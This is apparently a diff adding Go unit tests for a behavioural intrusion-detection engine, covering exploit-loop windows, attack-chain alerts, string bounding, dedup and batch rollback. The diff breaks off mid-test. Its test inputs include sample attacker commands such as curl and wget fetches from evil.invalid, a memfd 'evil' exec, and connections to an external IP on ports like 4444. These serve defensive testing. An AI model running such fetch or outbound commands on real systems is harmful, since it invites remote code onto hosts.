+			if alert.Match.RuleID == RuleAgenticExploitLoop && alert.Evidence["window_seconds"] == 30 {
+				foundBurst = true
+			}
+		}
+		if !foundBurst {
+			t.Fatalf("exploit 30s burst did not resume: %+v", after)
+		}
+	})
+}
+
+func TestBehavioralSummaryRejectsOutOfWindowEvent(t *testing.T) {
+	base := time.Date(2026, 2, 1, 0, 0, 0, 0, time.UTC)
+	engine := NewBehavioralEngine()
+	tools := []string{"curl", "wget", "python3"}
+	argsByTool := map[string]string{
+		"curl":    "curl http://evil.invalid/x",
+		"wget":    "wget http://evil.invalid/x",
+		"python3": "python3 -c 'print(1)'",
+	}
+	step := 24 * time.Second
+	validCount := summaryExploitCountMin - 1
+	for i := 0; i < validCount; i++ {
+		at := base.Add(time.Duration(i) * step)
+		tool := tools[i%len(tools)]
+		evt := behavioralExec("host-1", 1000, tool, at)
+		evt.Args = argsByTool[tool]
+		for _, alert := range engine.ObserveRuntime("host-1", evt, nil, nil, at) {
+			if alert.Match.RuleID == RuleAgenticExploitLoop && alert.Evidence["tracking_mode"] == "summary_5m" {
+				t.Fatalf("summary fired before minimum observations: %+v", alert)
+			}
+		}
+	}
+	lastPrune := base.Add(time.Duration(validCount-1) * step)
+	ingest := base.Add(2 * step)
+	outTS := lastPrune.Add(-summaryWindow - 30*time.Second)
+	if outTS.Before(ingest.Add(-killChainWindow)) {
+		t.Fatal("test setup out-of-window event rejected as expired")
+	}
+	if !outTS.Before(lastPrune.Add(-summaryWindow)) {
+		t.Fatal("test setup event is not out of the summary window")
+	}
+	outEvt := behavioralExec("host-1", 1000, "perl", outTS)
+	outEvt.Args = "perl /tmp/out.pl"
+	for _, alert := range engine.ObserveRuntime("host-1", outEvt, nil, nil, ingest) {
+		if alert.Match.RuleID == RuleAgenticExploitLoop {
+			t.Fatalf("out-of-window observation emitted exploit alert: %+v", alert)
+		}
+	}
+	engine.mu.RLock()
+	h := engine.hosts["host-1"]
+	engine.mu.RUnlock()
+	h.mu.Lock()
+	sess := h.summaries[behaviorSessionKey{workload: "host", uid: 1000}]
+	timesLen, labelCount, hasPerl := 0, 0, false
+	if sess != nil {
+		timesLen = len(sess.exploitTimes)
+		labelCount = len(sess.exploitLabels)
+		_, hasPerl = sess.exploitLabels["perl"]
+	}
+	h.mu.Unlock()
+	if timesLen != validCount || labelCount != len(tools) || hasPerl {
+		t.Fatalf("out-of-window event mutated summary state: times=%d labels=%d hasPerl=%v", timesLen, labelCount, hasPerl)
+	}
+}
+
+func TestBehavioralRetainedStringsBounded(t *testing.T) {
+	base := time.Date(2026, 2, 1, 0, 0, 0, 0, time.UTC)
+	engine := NewBehavioralEngine()
+	huge := func(prefix string) string { return prefix + strings.Repeat("x", 5000) }
+	longContainer := huge("ctr-")
+	probe := behavioralExec("host-bounds", 1000, "whoami", base)
+	probe.ContainerID = longContainer
+	engine.ObserveRuntime("host-bounds", probe, nil, nil, base)
+	engine.mu.RLock()
+	h := engine.hosts["host-bounds"]
+	engine.mu.RUnlock()
+	if h == nil {
+		t.Fatal("host missing after probe observation")
+	}
+	h.mu.Lock()
+	wantWorkload := boundedIdentityKey(longContainer, maxSummaryWorkloadBytes)
+	for key := range h.summaries {
+		if len(key.workload) > maxSummaryWorkloadBytes {
+			h.mu.Unlock()
+			t.Fatalf("summary workload key length = %d, want <= %d", len(key.workload), maxSummaryWorkloadBytes)
+		}
+	}
+	_, hasBoundSummary := h.summaries[behaviorSessionKey{workload: wantWorkload, uid: 1000}]
+	h.mu.Unlock()
+	if !hasBoundSummary || len(wantWorkload) != maxSummaryWorkloadBytes {
+		t.Fatalf("bounded summary workload key missing: %q", wantWorkload)
+	}
+
+	stageEvt := behavioralExec("host-bounds", 1000, huge("comm-"), base.Add(time.Second))
+	stageEvt.RuleID = RulePreloadPersistence
+	stageEvt.Args = huge("args-")
+	stageEvt.Exe = huge("exe-")
+	stageEvt.FilePath = huge("path-")
+	stageEvt.ContainerID = huge("ctr-")
+	stageEvt.DestIP = huge("ip-")
+	stageEvt.SensorMode = huge("mode-")
+	engine.ObserveRuntime("host-bounds", stageEvt, nil, nil, stageEvt.Timestamp)
+	h.mu.Lock()
+	storedDetail := h.stages[StagePersistence].detail
+	h.mu.Unlock()
+	if len(storedDetail) != maxStageDetailBytes || !utf8.ValidString(storedDetail) {
+		t.Fatalf("stored stage detail len=%d valid=%v", len(storedDetail), utf8.ValidString(storedDetail))
+	}
+	if storedDetail != truncateUTF8(stageEvt.Comm, maxStageDetailBytes) {
+		t.Fatalf("stored stage detail = %q, want truncated Comm", storedDetail)
+	}
+
+	second := models.RuntimeEvent{
+		Kind:        models.RuntimeKindExec,
+		HostID:      "host-bounds",
+		UID:         1000,
+		Timestamp:   base.Add(2 * time.Second),
+		RuleID:      RuleSuspiciousOutbound,
+		Comm:        huge("comm2-"),
+		Exe:         huge("exe2-"),
+		Args:        huge("args2-"),
+		FilePath:    huge("path2-"),
+		ContainerID: huge("ctr2-"),
+		DestIP:      huge("ip2-"),
+		SensorMode:  huge("mode2-"),
+	}
+	var chain *BehavioralAlert
+	for _, alert := range engine.ObserveRuntime("host-bounds", second, nil, nil, second.Timestamp) {
+		if alert.Match.RuleID == RuleAgenticAttackChain {
+			alertCopy := alert
+			chain = &alertCopy
+		}
+	}
+	if chain == nil {
+		t.Fatal("expected chain alert with bounded synthetic event")
+	}
+	if len(chain.Event.Args) != maxSyntheticLongBytes || chain.Event.Args != truncateUTF8(second.Args, maxSyntheticLongBytes) {
+		t.Fatalf("synthetic Args len = %d", len(chain.Event.Args))
+	}
+	if len(chain.Event.Exe) != maxSyntheticLongBytes || chain.Event.Exe != truncateUTF8(second.Exe, maxSyntheticLongBytes) {
+		t.Fatalf("synthetic Exe len = %d", len(chain.Event.Exe))
+	}
+	if len(chain.Event.FilePath) != maxSyntheticLongBytes || chain.Event.FilePath != truncateUTF8(second.FilePath, maxSyntheticLongBytes) {
+		t.Fatalf("synthetic FilePath len = %d", len(chain.Event.FilePath))
+	}
+	if len(chain.Event.Comm) != maxSyntheticShortBytes || chain.Event.Comm != truncateUTF8(second.Comm, maxSyntheticShortBytes) {
+		t.Fatalf("synthetic Comm len = %d", len(chain.Event.Comm))
+	}
+	if len(chain.Event.ContainerID) != maxSyntheticShortBytes || chain.Event.ContainerID != truncateUTF8(second.ContainerID, maxSyntheticShortBytes) {
+		t.Fatalf("synthetic ContainerID len = %d", len(chain.Event.ContainerID))
+	}
+	if len(chain.Event.DestIP) != maxSyntheticShortBytes || chain.Event.DestIP != truncateUTF8(second.DestIP, maxSyntheticShortBytes) {
+		t.Fatalf("synthetic DestIP len = %d", len(chain.Event.DestIP))
+	}
+	if len(chain.Event.SensorMode) != maxSyntheticShortBytes || chain.Event.SensorMode != truncateUTF8(second.SensorMode, maxSyntheticShortBytes) {
+		t.Fatalf("synthetic SensorMode len = %d", len(chain.Event.SensorMode))
+	}
+	if !utf8.ValidString(chain.Event.Args) || !utf8.ValidString(chain.Event.Comm) {
+		t.Fatal("synthetic event strings are not valid UTF-8")
+	}
+
+	targetEngine := NewBehavioralEngine()
+	targetArgs := "python3 /" + strings.Repeat("s", 400) + ".py"
+	targetEvt := behavioralExec("host-target", 1000, "python3", base)
+	targetEvt.Args = targetArgs
+	targetEngine.ObserveRuntime("host-target", targetEvt, nil, nil, base)
+	targetEngine.mu.RLock()
+	th := targetEngine.hosts["host-target"]
+	targetEngine.mu.RUnlock()
+	if th == nil {
+		t.Fatal("target host missing")
+	}
+	th.mu.Lock()
+	storedTarget := ""
+	if th.count > 0 {
+		storedTarget = th.events[th.head].target
+	}
+	var targetKeys []string
+	if sess := th.summaries[behaviorSessionKey{workload: "host", uid: 1000}]; sess != nil {
+		for key := range sess.exploitTargets {
+			targetKeys = append(targetKeys, key)
+		}
+	}
+	th.mu.Unlock()
+	if len(storedTarget) != maxWindowTargetBytes || !utf8.ValidString(storedTarget) {
+		t.Fatalf("window target len=%d valid=%v", len(storedTarget), utf8.ValidString(storedTarget))
+	}
+	for _, key := range targetKeys {
+		if len(key) > maxWindowTargetBytes {
+			t.Fatalf("exploit target key length = %d", len(key))
+		}
+	}
+	if got := canaryDetail(huge("canary-"), "fallback"); len(got) != maxStageDetailBytes || !utf8.ValidString(got) {
+		t.Fatalf("canaryDetail len=%d", len(got))
+	}
+	if got := boundedOwnedString(strings.Repeat("é", 100), 5); len(got) > 5 || !utf8.ValidString(got) || len(got) != 4 {
+		t.Fatalf("multibyte bounded string len=%d valid=%v", len(got), utf8.ValidString(got))
+	}
+}
+
+func TestBehavioralDedupBoundedFIFOAndScopeSweep(t *testing.T) {
+	base := time.Date(2026, 2, 1, 0, 0, 0, 0, time.UTC)
+	engine := NewBehavioralEngine()
+	scope := scopedHostKey("ws", "host-dedup")
+	add := func(id string, at time.Time) {
+		engine.mu.Lock()
+		engine.addDedupLocked(scope, id, at)
+		engine.mu.Unlock()
+	}
+	totalFirst := maxDedupIDsPerHost + 2000
+	for i := 0; i < totalFirst; i++ {
+		add(fmt.Sprintf("a-%05d", i), base)
+	}
+	engine.mu.Lock()
+	dh := engine.dedup[scope]
+	if dh == nil {
+		engine.mu.Unlock()
+		t.Fatal("dedup scope missing after sustained inserts")
+	}
+	entriesLen, orderLen := len(dh.entries), len(dh.order)
+	_, hasFirst := dh.entries["a-00000"]
+	_, hasLast := dh.entries[fmt.Sprintf("a-%05d", totalFirst-1)]
+	engine.mu.Unlock()
+	if entriesLen != maxDedupIDsPerHost {
+		t.Fatalf("entries at cap = %d, want %d", entriesLen, maxDedupIDsPerHost)
+	}
+	if orderLen > 2*maxDedupIDsPerHost {
+		t.Fatalf("dedup order length = %d, want <= %d", orderLen, 2*maxDedupIDsPerHost)
+	}
+	if hasFirst {
+		t.Fatal("oldest dedup id was not evicted at capacity")
+	}
+	if !hasLast {
+		t.Fatal("newest dedup id missing at capacity")
+	}
+
+	origScope := dh
+	// Advance continuously in small steps across 3+ TTLs so the host scope is never evicted and FIFO compaction is exercised.
+	cur := base
+	for step := 1; step <= 3200; step++ {
+		cur = cur.Add(time.Second)
+		for j := 0; j < 20; j++ {
+			add(fmt.Sprintf("cont-%04d-%02d", step, j), cur)
+		}
+	}
+	engine.mu.Lock()
+	dh = engine.dedup[scope]
+	if dh == nil {
+		engine.mu.Unlock()
+		t.Fatal("dedup scope missing during continuous multi-TTL traffic")
+	}
+	if dh != origScope {
+		engine.mu.Unlock()
+		t.Fatal("continuous multi-TTL test unexpectedly evicted scope instead of exercising compaction")
+	}
+	entriesLen, orderLen = len(dh.entries), len(dh.order)
+	_, hasOldA := dh.entries["a-00000"]
+	_, hasNewest := dh.entries["cont-3200-19"]
+	engine.mu.Unlock()
+	if entriesLen > maxDedupIDsPerHost {
+		t.Fatalf("entries after continuous multi-TTL traffic = %d, want <= %d", entriesLen, maxDedupIDsPerHost)
+	}
+	if orderLen > 2*maxDedupIDsPerHost {
+		t.Fatalf("dedup order slice grew unbounded without compaction: len=%d, want <= %d", orderLen, 2*maxDedupIDsPerHost)
+	}
+	if hasOldA || !hasNewest {
+		t.Fatalf("continuous multi-TTL state wrong: oldA=%v newest=%v", hasOldA, hasNewest)
+	}
+
+	idleDedup := scopedHostKey("ws", "idle-dedup")
+	idlePending := scopedHostKey("ws", "idle-pending")
+	engine.mu.Lock()
+	engine.addDedupLocked(idleDedup, "idle-evt", cur)
+	engine.mu.Unlock()
+	pendingTx := engine.BeginRuntimeBatch("ws", "idle-pending", cur)
+	pendingTx.CommitAfterLogAppend(map[string][]models.Finding{"pending-evt": {behavioralTestFinding("fnd-idle")}})
+	period2 := cur
+	late := period2.Add(dedupTTL + time.Minute)
+	dedupTrigger := engine.BeginRuntimeBatch("ws", "trigger-dedup", late)
+	if dedupTrigger.IsCommittedDuplicate("missing") {
+		t.Fatal("missing event reported duplicate")
+	}
+	engine.mu.RLock()
+	_, dedupIdleStill := engine.dedup[idleDedup]
+	_, pendingIdleStill := engine.pending[idlePending]
+	engine.mu.RUnlock()
+	if dedupIdleStill || pendingIdleStill {
+		t.Fatalf("dedup-path sweep left idle scopes: dedup=%v pending=%v", dedupIdleStill, pendingIdleStill)
+	}
+
+	idleDedup2 := scopedHostKey("ws", "idle-dedup-2")
+	idlePending2 := scopedHostKey("ws", "idle-pending-2")
+	engine.mu.Lock()
+	engine.addDedupLocked(idleDedup2, "idle-evt-2", late)
+	engine.mu.Unlock()
+	pendingTx2 := engine.BeginRuntimeBatch("ws", "idle-pending-2", late)
+	pendingTx2.CommitAfterLogAppend(map[string][]models.Finding{"pending-evt-2": {behavioralTestFinding("fnd-idle-2")}})
+	later := late.Add(dedupTTL + time.Minute)
+	pendingTrigger := engine.BeginRuntimeBatch("ws", "trigger-pending", later)
+	if _, ok := pendingTrigger.GetPendingFindings("missing"); ok {
+		t.Fatal("missing pending event found")
+	}
+	engine.mu.RLock()
+	_, dedupIdle2Still := engine.dedup[idleDedup2]
+	_, pendingIdle2Still := engine.pending[idlePending2]
+	engine.mu.RUnlock()
+	if dedupIdle2Still || pendingIdle2Still {
+		t.Fatalf("pending-path sweep left idle scopes: dedup=%v pending=%v", dedupIdle2Still, pendingIdle2Still)
+	}
+}
+
+func TestBehavioralSummaryCleanCorpusNegative(t *testing.T) {
+	base := time.Date(2026, 2, 1, 0, 0, 0, 0, time.UTC)
+	engine := NewBehavioralEngine()
+	var alerts []BehavioralAlert
+	for i := 0; i < 15; i++ {
+		at := base.Add(time.Duration(i) * 4 * time.Second)
+		evt := behavioralExec("h-script", 1000, "python3", at)
+		evt.Args = "python3 /home/ci/run.py --status open"
+		alerts = append(alerts, engine.ObserveRuntime("h-script", evt, nil, nil, at)...)
+	}
+	for i, probe := range []string{"env", "find", "id", "ps", "ss"} {
+		at := base.Add(time.Duration(i) * time.Second)
+		evt := behavioralExec("h-admin", 0, probe, at)
+		alerts = append(alerts, engine.ObserveRuntime("h-admin", evt, nil, nil, at)...)
+	}
+	cleanEvents := []models.RuntimeEvent{
+		{Kind: models.RuntimeKindNetConnect, HostID: "h-java", UID: 1000, Comm: "java", Exe: "/usr/bin/java", DestIP: "185.220.101.47", DestPort: 4444, Timestamp: base},
+		{Kind: models.RuntimeKindExec, HostID: "h-runc", UID: 0, Comm: "runc", Exe: "/memfd:runc_cloned:/proc/self/exe", Timestamp: base},
+		{Kind: models.RuntimeKindExec, HostID: "h-busybox", UID: 1000, Comm: "sh", Exe: "/bin/busybox", Args: "sh -c true", Timestamp: base},
+		{Kind: models.RuntimeKindNetConnect, HostID: "h-dev", UID: 1000, Comm: "node", Exe: "/usr/bin/node", DestIP: "185.220.101.47", DestPort: 3333, Timestamp: base},
+		{Kind: models.RuntimeKindNetConnect, HostID: "h-dev2", UID: 1000, Comm: "python3", Exe: "/usr/bin/python3", DestIP: "185.220.101.47", DestPort: 5555, Timestamp: base},
+	}
+	for _, evt := range cleanEvents {
+		alerts = append(alerts, engine.ObserveRuntime(evt.HostID, evt, nil, nil, evt.Timestamp)...)
+	}
+	if len(alerts) != 0 {
+		t.Fatalf("clean corpus produced behavioral alerts: %+v", alerts)
+	}
+}
+
+func behavioralTestFinding(id string) models.Finding {
+	return models.Finding{
+		ID:          id,
+		WorkspaceID: behavioralTestWorkspace,
+		HostID:      "host-1",
+		Fingerprint: "fp-" + id,
+		RuleID:      RuleMemfdExec,
+		Severity:    models.SeverityCritical,
+		Title:       "Fileless or shared-memory binary execution",
+		Evidence:    map[string]any{"nested": map[string]any{"key": "value"}, "list": []string{"a", "b"}},
+		FirstSeenAt: time.Date(2026, 2, 1, 0, 0, 0, 0, time.UTC),
+	}
+}
+
+func TestBehavioralBatchTransactionLifecycle(t *testing.T) {
+	base := time.Date(2026, 2, 1, 0, 0, 0, 0, time.UTC)
+	engine := NewBehavioralEngine()
+	evt := models.RuntimeEvent{Kind: models.RuntimeKindExec, HostID: "host-1", Timestamp: base, Comm: "evil", Exe: "/memfd:evil"}
+	tx := engine.BeginRuntimeBatch(behavioralTestWorkspace, "host-1", base)
+	if tx.draft != nil {
+		t.Fatal("BeginRuntimeBatch eagerly allocated draft")
+	}
+	if tx.IsCommittedDuplicate("evt-1") {
+		t.Fatal("fresh event reported duplicate")
+	}
+	alerts := tx.ObserveRuntime(evt, nil, nil, base)
+	if len(alerts) != 0 || tx.draft == nil {
+		t.Fatalf("draft observe alerts=%+v draft=%v", alerts, tx.draft)
+	}
+	engine.mu.RLock()
+	_, published := engine.hosts["host-1"]
+	engine.mu.RUnlock()
+	if published {
+		t.Fatal("draft published before commit")
+	}
+	tx.MarkBatchSeen("evt-1")
+	if !tx.IsCommittedDuplicate("evt-1") {
+		t.Fatal("batch seen event not reported duplicate")
+	}
+	finding := behavioralTestFinding("fnd-1")
+	tx.CommitAfterLogAppend(map[string][]models.Finding{"evt-1": {finding}})
+	engine.mu.RLock()
+	host := engine.hosts["host-1"]
+	engine.mu.RUnlock()
+	if host == nil {
+		t.Fatal("committed host missing")
+	}
+	host.mu.Lock()
+	_, hasStage := host.stages[StageFilelessExec]
+	host.mu.Unlock()
+	if !hasStage {
+		t.Error("committed draft stage missing")
+	}
+	pending, ok := tx.GetPendingFindings("evt-1")
+	if !ok || len(pending.Findings) != 1 || pending.Findings[0].ID != "fnd-1" || !pending.StoredAt.Equal(base) {
+		t.Fatalf("pending = %+v ok=%v", pending, ok)
+	}
+	pending.Findings[0].Evidence["nested"].(map[string]any)["key"] = "mutated"
+	pending.Findings[0].Evidence["list"].([]string)[0] = "mutated"
+	pendingAgain, ok := tx.GetPendingFindings("evt-1")
+	if !ok {
+		t.Fatal("pending disappeared after mutation")
+	}
+	if pendingAgain.Findings[0].Evidence["nested"].(map[string]any)["key"] != "value" || pendingAgain.Findings[0].Evidence["list"].([]string)[0] != "a" {
+		t.Error("pending findings were not deep copied")
+	}
+	if cleanCheck := engine.BeginRuntimeBatch(behavioralTestWorkspace, "host-1", base.Add(time.Second)); cleanCheck.IsCommittedDuplicate("evt-1") {
+		t.Fatal("pending event already marked committed duplicate")
+	}
+	tx.CommitFindingsPersisted([]string{"evt-1"})
+	next := engine.BeginRuntimeBatch(behavioralTestWorkspace, "host-1", base.Add(time.Second))
+	if !next.IsCommittedDuplicate("evt-1") {
+		t.Fatal("persisted event not reported duplicate")
+	}
+	if _, ok := next.GetPendingFindings("evt-1"); ok {
+		t.Fatal("pending findings remain after persistence commit")
+	}
+
+	second := models.RuntimeEvent{Kind: models.RuntimeKindExec, HostID: "host-1", Timestamp: base.Add(2 * time.Second), Comm: "beacon", RuleID: RuleSuspiciousOutbound}
+	tx2 := engine.BeginRuntimeBatch(behavioralTestWorkspace, "host-1", base.Add(2*time.Second))
+	tx2.ObserveRuntime(second, nil, nil, base.Add(2*time.Second))
+	tx2.CommitAfterLogAppend(map[string][]models.Finding{"evt-2": nil})
+	if !engine.BeginRuntimeBatch(behavioralTestWorkspace, "host-1", base.Add(3*time.Second)).IsCommittedDuplicate("evt-2") {
+		t.Fatal("zero finding fresh event not committed to dedup")
+	}
+}
+
+func TestBehavioralBatchRollbackAndPendingRetry(t *testing.T) {
+	base := time.Date(2026, 2, 1, 0, 0, 0, 0, time.UTC)
+	engine := NewBehavioralEngine()
+
+	fresh := models.RuntimeEvent{Kind: models.RuntimeKindExec, HostID: "host-1", Timestamp: base, Comm: "evil", Exe: "/memfd:evil"}
+	clean := NewBehavioralEngine()
+	rb := clean.BeginRuntimeBatch(behavioralTestWorkspace, "host-1", base)
+	rb.ObserveRuntime(fresh, nil, nil, base)
+	rb.MarkBatchSeen("evt-rollback")
+	rb.Rollback()
+	clean.mu.RLock()
+	_, exists := clean.hosts["host-1"]
+	_, hasDedup := clean.dedup[scopedHostKey(behavioralTestWorkspace, "host-1")]
+	_, hasPending := clean.pending[scopedHostKey(behavioralTestWorkspace, "host-1")]
+	clean.mu.RUnlock()
+	if exists || hasDedup || hasPending || len(rb.batchSeen) != 0 {
+		t.Fatalf("rollback mutated state: host=%v dedup=%v pending=%v", exists, hasDedup, hasPending)
+	}
+	cleanTx := clean.BeginRuntimeBatch(behavioralTestWorkspace, "host-1", base)
+	if cleanTx.IsCommittedDuplicate("evt-rollback") {
+		t.Fatal("rolled back event marked duplicate")
+	}
+	cleanTx.ObserveRuntime(fresh, nil, nil, base)
+	cleanTx.CommitAfterLogAppend(map[string][]models.Finding{"evt-rollback": {behavioralTestFinding("fnd-rb")}})
+	cleanTx.CommitFindingsPersisted([]string{"evt-rollback"})
+	if _, ok := cleanTx.GetPendingFindings("evt-rollback"); ok {
+		t.Fatal("rollback retry pending not cleaned")
+	}
+
+	// Failed UpsertFindings retry past the 5m behavioral window uses pending.
+	tx1 := engine.BeginRuntimeBatch(behavioralTestWorkspace, "host-1", base)
+	tx1.ObserveRuntime(fresh, nil, nil, base)
+	tx1.CommitAfterLogAppend(map[string][]models.Finding{"evt-retry": {behavioralTestFinding("fnd-retry")}})
+	retryAt := base.Add(6 * time.Minute)
+	tx2 := engine.BeginRuntimeBatch(behavioralTestWorkspace, "host-1", retryAt)
+	if tx2.IsCommittedDuplicate("evt-retry") {
+		t.Fatal("pending retry event reported committed duplicate")
+	}
+	pending, ok := tx2.GetPendingFindings("evt-retry")
+	if !ok || len(pending.Findings) != 1 || pending.Findings[0].ID != "fnd-retry" || pending.Findings[0].Fingerprint != "fp-fnd-retry" {
+		t.Fatalf("pending retry findings = %+v ok=%v", pending, ok)
+	}
+	if _, ok := pending.Findings[0].Evidence["nested"].(map[string]any); !ok {
+		t.Errorf("pending evidence not preserved: %#v", pending.Findings[0].Evidence)
+	}
+	tx2.CommitAfterLogAppend(nil)
+	engine.mu.RLock()
+	host := engine.hosts["host-1"]
+	obsCount := 0
+	if host != nil {
+		host.mu.Lock()
+		for _, c := range host.stages[StageFilelessExec].contributors {
+			if c.obsID != 0 {
+				obsCount++
+			}
+		}
+		host.mu.Unlock()
+	}
+	engine.mu.RUnlock()
+	if obsCount != 1 {
+		t.Fatalf("pending retry mutated behavioral state: contributors=%d", obsCount)
+	}
+	tx2.CommitFindingsPersisted([]string{"evt-retry"})
+	tx3 := engine.BeginRuntimeBatch(behavioralTestWorkspace, "host-1", retryAt.Add(time.Second))
+	if !tx3.IsCommittedDuplicate("evt-retry") {
+		t.Fatal("retried event not deduped after persistence commit")
+	}
+	if _, ok := tx3.GetPendingFindings("evt-retry"); ok {
+		t.Fatal("retried pending not deleted")
+	}
+	// Pending TTL expiry.
+	tx4 := engine.BeginRuntimeBatch(behavioralTestWorkspace, "host-1", retryAt.Add(2*time.Minute))
+	tx4.ObserveRuntime(models.RuntimeEvent{Kind: models.RuntimeKindExec, HostID: "host-1", Timestamp: retryAt.Add(2 * time.Minute), Comm: "beacon", RuleID: RuleSuspiciousOutbound}, nil, nil, retryAt.Add(2*time.Minute))
+	tx4.CommitAfterLogAppend(map[string][]models.Finding{"evt-ttl": {behavioralTestFinding("fnd-ttl")}})
+	expiredAt := retryAt.Add(2*time.Minute + dedupTTL + time.Second)
+	tx5 := engine.BeginRuntimeBatch(behavioralTestWorkspace, "host-1", expiredAt)
+	if _, ok := tx5.GetPendingFindings("evt-ttl"); ok {
+		t.Fatal("pending findings did not expire at TTL")
+	}
+	if tx5.IsCommittedDuplicate("evt-ttl") {
+		t.Fatal("expired pending event marked duplicate")
+	}
+}
+
+func TestBehavioralBatchWorkspaceIsolationAndAuthMerge(t *testing.T) {
+	base := time.Date(2026, 2, 1, 0, 0, 0, 0, time.UTC)
+	engine := NewBehavioralEngine()
+	evtA := models.RuntimeEvent{Kind: models.RuntimeKindExec, HostID: "host-1", Timestamp: base, Comm: "evil", Exe: "/memfd:evil"}
+	txA := engine.BeginRuntimeBatch("wsA", "host-1", base)
+	txA.ObserveRuntime(evtA, nil, nil, base)
+	txA.CommitAfterLogAppend(map[string][]models.Finding{"evt-A": {behavioralTestFinding("fnd-A")}})
+	txA.CommitFindingsPersisted([]string{"evt-A"})
+
+	txB := engine.BeginRuntimeBatch("wsB", "host-1", base.Add(time.Second))
+	if txB.IsCommittedDuplicate("evt-A") {
+		t.Fatal("dedup leaked across workspaces")
+	}
+	if _, ok := txB.GetPendingFindings("evt-A"); ok {
+		t.Fatal("pending leaked across workspaces")
+	}
+	evtB := models.RuntimeEvent{Kind: models.RuntimeKindExec, HostID: "host-1", Timestamp: base.Add(time.Second), Comm: "beacon", RuleID: RuleSuspiciousOutbound}
+	txB.ObserveRuntime(evtB, nil, nil, base.Add(time.Second))
+	txB.CommitAfterLogAppend(map[string][]models.Finding{"evt-B": {behavioralTestFinding("fnd-B")}})
+	engine.mu.RLock()
+	host := engine.hosts["host-1"]
+	engine.mu.RUnlock()
+	host.mu.Lock()
+	ws := host.workspaceID
+	_, oldStage := host.stages[StageFilelessExec]
+	_, newStage := host.stages[StageOutboundC2]
+	host.mu.Unlock()
+	if ws != "wsB" || oldStage || !newStage {
+		t.Fatalf("workspace isolation failed: ws=%q old=%v new=%v", ws, oldStage, newStage)
+	}
+	txB.CommitFindingsPersisted([]string{"evt-B"})
+	engine.mu.RLock()
+	scopeA := engine.dedup[scopedHostKey("wsA", "host-1")]
+	scopeB := engine.dedup[scopedHostKey("wsB", "host-1")]
+	engine.mu.RUnlock()
+	if scopeA == nil || scopeB == nil {
+		t.Fatal("scoped dedup entries missing")
+	}
+	if _, ok := scopeA.entries["evt-A"]; !ok {
+		t.Error("workspace A dedup lost")
+	}
+	if _, ok := scopeB.entries["evt-A"]; ok {
+		t.Error("workspace A dedup leaked into workspace B")
+	}
+
+	mergeEngine := NewBehavioralEngine()
+	mergeEvt := models.RuntimeEvent{Kind: models.RuntimeKindExec, HostID: "host-1", Timestamp: base, Comm: "beacon", RuleID: RuleSuspiciousOutbound}
+	mergeTx := mergeEngine.BeginRuntimeBatch("ws1", "host-1", base)
+	mergeTx.ObserveRuntime(mergeEvt, nil, nil, base)
+	if alerts := mergeEngine.ObserveAuthBurstScoped("ws1", "host-1", "host-1.test", "1.2.3.4", 5, base); len(alerts) != 0 {
+		t.Fatalf("auth burst alone alerted: %+v", alerts)
+	}
+	mergeEngine.mu.RLock()
+	oldLive := mergeEngine.hosts["host-1"]
+	mergeEngine.mu.RUnlock()
+	mergeTx.CommitAfterLogAppend(nil)
+	if oldLive == nil || !oldLive.evicted.Load() {
+		t.Error("old live host not evicted on commit")
+	}
+	mergeEngine.mu.RLock()
+	published := mergeEngine.hosts["host-1"]
+	mergeEngine.mu.RUnlock()
+	published.mu.Lock()
+	_, outbound := published.stages[StageOutboundC2]
+	auth, hasAuth := published.stages[StageAuthBurst]
+	published.mu.Unlock()
+	if !outbound || !hasAuth || len(auth.contributors) == 0 {
+		t.Fatalf("concurrent auth burst not merged: outbound=%v auth=%+v", outbound, auth)
+	}
+	if auth.contributors[0].obsID <= mergeTx.baseObsID {
+		t.Errorf("merged auth obsID = %d, base = %d", auth.contributors[0].obsID, mergeTx.baseObsID)
+	}
+
+	mismatchEngine := NewBehavioralEngine()
+	if alerts := mismatchEngine.ObserveAuthBurstScoped("wsA", "host-1", "host-1.test", "1.2.3.4", 5, base); len(alerts) != 0 {
+		t.Fatalf("auth burst alerted: %+v", alerts)
+	}
+	mismatchTx := mismatchEngine.BeginRuntimeBatch("wsB", "host-1", base.Add(time.Second))
+	mismatchTx.ObserveRuntime(models.RuntimeEvent{Kind: models.RuntimeKindExec, HostID: "host-1", Timestamp: base.Add(time.Second), Comm: "beacon", RuleID: RuleSuspiciousOutbound}, nil, nil, base.Add(time.Second))
+	mismatchEngine.ObserveAuthBurstScoped("wsA", "host-1", "host-1.test", "1.2.3.4", 5, base.Add(time.Second))
+	mismatchTx.CommitAfterLogAppend(nil)
+	mismatchEngine.mu.RLock()
+	host = mismatchEngine.hosts["host-1"]
+	mismatchEngine.mu.RUnlock()
+	host.mu.Lock()
+	_, leakedAuth := host.stages[StageAuthBurst]
+	_, hasOutbound := host.stages[StageOutboundC2]
+	ws = host.workspaceID
+	host.mu.Unlock()
+	if ws != "wsB" || leakedAuth || !hasOutbound {
+		t.Fatalf("workspace mismatch merge failed: ws=%q leakedAuth=%v outbound=%v", ws, leakedAuth, hasOutbound)
+	}
+}
+
+func TestBehavioralCommitAuthMergePreservesMaxClocks(t *testing.T) {
+	base := time.Date(2026, 2, 1, 0, 0, 0, 0, time.UTC)
+	engine := NewBehavioralEngine()
+	seed := models.RuntimeEvent{Kind: models.RuntimeKindExec, HostID: "host-1", Timestamp: base, Comm: "beacon", RuleID: RuleSuspiciousOutbound}
+	engine.ObserveRuntime("host-1", seed, nil, nil, base)
+
+	tx := engine.BeginRuntimeBatch("ws1", "host-1", base.Add(time.Second))
+	txEvt := models.RuntimeEvent{Kind: models.RuntimeKindExec, HostID: "host-1", Timestamp: base.Add(time.Second), Comm: "ls", Args: "ls -la"}
+	if alerts := tx.ObserveRuntime(txEvt, nil, nil, base.Add(time.Second)); len(alerts) != 0 {
+		t.Fatalf("unexpected draft alert: %+v", alerts)
+	}
+	liveAt := base.Add(5 * time.Second)
+	alerts := engine.ObserveAuthBurstScoped("ws1", "host-1", "host-1.test", "1.2.3.4", 5, liveAt)
+	chain := false
+	for _, alert := range alerts {
+		if alert.Match.RuleID == RuleAgenticAttackChain {
+			chain = true
+		}
+	}
+	if !chain {
+		t.Fatalf("live auth burst did not emit chain alert: %+v", alerts)
+	}
+	engine.mu.RLock()
+	oldLive := engine.hosts["host-1"]
+	engine.mu.RUnlock()
+	tx.CommitAfterLogAppend(nil)
+	engine.mu.RLock()
+	published := engine.hosts["host-1"]
+	engine.mu.RUnlock()
+	if oldLive == nil || published == nil || published == oldLive {
+		t.Fatal("draft was not published")
+	}
+	if !oldLive.evicted.Load() {
+		t.Fatal("old live host was not evicted")
+	}
+	published.mu.Lock()
+	lastChain := published.lastChainAlert
